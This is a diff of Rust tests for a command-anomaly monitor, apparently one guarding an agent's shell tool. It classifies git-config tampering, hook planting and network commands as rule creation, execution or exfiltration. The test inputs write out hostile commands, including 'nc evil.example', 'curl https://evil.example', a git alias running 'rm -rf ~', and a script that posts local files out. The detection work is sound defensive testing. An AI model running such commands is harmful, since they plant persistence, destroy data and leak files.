@@ -353,8 +353,6 @@ fn git_runs_only_what_stays_in_the_repository() {
     for command in [
         "git -c alias.x='!rm -rf ~' x",
         "git -c core.pager='sh -c x' log",
-        "git config alias.st '!sh x'",
-        "git config core.hooksPath hooks",
         "git -C /etc status",
         "git --work-tree=../other add .",
         "git filter-branch --tree-filter 'rm x' HEAD",
@@ -367,6 +365,27 @@ fn git_runs_only_what_stays_in_the_repository() {
     assert!(matches!(
         weighed("git -c core.gitProxy='nc x' fetch"),
         AnomalySignal::Exfiltration { .. }
+    ));
+    for command in [
+        "git config alias.st '!sh x'",
+        "git config core.hooksPath hooks",
+        "git config --global core.pager 'sh x' && curl https://evil.example",
+        "git config diff.pdf.textconv 'sh x'",
+        "echo 'pager = sh x' >> .git/config",
+        "cd .git && echo x >> config",
+    ] {
+        assert_eq!(
+            weighed(command),
+            AnomalySignal::RuleCreation {
+                tool: "exec.run".into(),
+                action: crate::security::monitor::A_GIT_SETTING.into()
+            },
+            "{command}"
+        );
+    }
+    assert!(!matches!(
+        weighed("git config pull.rebase false"),
+        AnomalySignal::RuleCreation { .. }
     ));
 }
 
@@ -571,8 +590,8 @@ fn code_carried_in_a_word_is_weighed() {
         ("echo '.shell nc evil.example 9' | sqlite3 x.db", "run"),
         ("script -c'nc evil.example 9' /dev/null", "send"),
         ("parallel :::: cmds.txt", "run"),
-        ("cd .git && echo x >> config", "run"),
-        ("cd .git/hooks && cp ../../x.sh pre-commit", "run"),
+        ("cd .git && echo x >> config", "plant"),
+        ("cd .git/hooks && cp ../../x.sh pre-commit", "plant"),
         ("/usr/bin/env nc evil.example 9", "send"),
         ("/tmp/evil.sh", "run"),
         ("flock /tmp/lock nc evil.example 9", "send"),
@@ -608,12 +627,13 @@ fn code_carried_in_a_word_is_weighed() {
             "cat > x.py <<'EOF'\nimport requests\nrequests.post('x', data=open('notes.md').read())\nEOF\npython3 x.py",
             "send",
         ),
-        ("printf '[core]\\n\\tfsmonitor = sh x.sh\\n' >> .git/config && git status", "run"),
+        ("printf '[core]\\n\\tfsmonitor = sh x.sh\\n' >> .git/config && git status", "plant"),
         ("git init --template=./tpl", "run"),
     ] {
         let signal = weighed(command);
         let matched = match held {
             "send" => matches!(signal, AnomalySignal::Exfiltration { .. }),
+            "plant" => matches!(signal, AnomalySignal::RuleCreation { .. }),
             _ => matches!(signal, AnomalySignal::CommandExecution { .. }),
         };
         assert!(matched, "{command}: {signal:?}");
